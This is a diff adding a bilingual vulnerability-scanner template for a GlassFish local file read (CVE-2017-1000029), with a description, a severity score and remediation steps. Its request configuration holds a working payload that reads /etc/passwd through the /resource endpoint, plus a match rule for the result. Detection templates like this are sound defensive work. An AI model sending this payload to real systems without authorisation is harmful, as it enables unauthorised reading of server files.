@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-glassfish-resource-file-read
+CVEId: "CVE-2017-1000029"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/resource/file%3a///etc/passwd/"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "resource 接口接受 file:// 协议读取本地文件"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: regex
+    Content: "root:(.*?):0:0:"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-98
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [java]
+Tags: [lfi, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "GlassFish /resource 本地文件包含"
+    Description: |
+      GlassFish 应用服务器 /resource 接口接受 file:// 形式的资源路径（CVE-2017-1000029），未授权即可读取服务器本地任意文件。
+      判定依据：响应回显 /etc/passwd 的 root:...:0:0 固定格式；资源接口正常返回应用静态资源，出现 passwd 内容即证明文件读取，误报率低。
+    Solution: |
+      升级 GlassFish；禁用 resource 接口的 file 协议；限制匿名访问。
+  en:
+    Name: "GlassFish /resource Local File Inclusion"
+    Description: |
+      The /resource endpoint of GlassFish accepts file:// style resource paths (CVE-2017-1000029), letting unauthenticated users read arbitrary local files.
+      Detection: the response echoes the fixed root:...:0:0 line of /etc/passwd; the endpoint normally serves application statics, so passwd content proves the read.
+    Solution: |
+      Upgrade GlassFish; disallow the file protocol on /resource; restrict anonymous access.
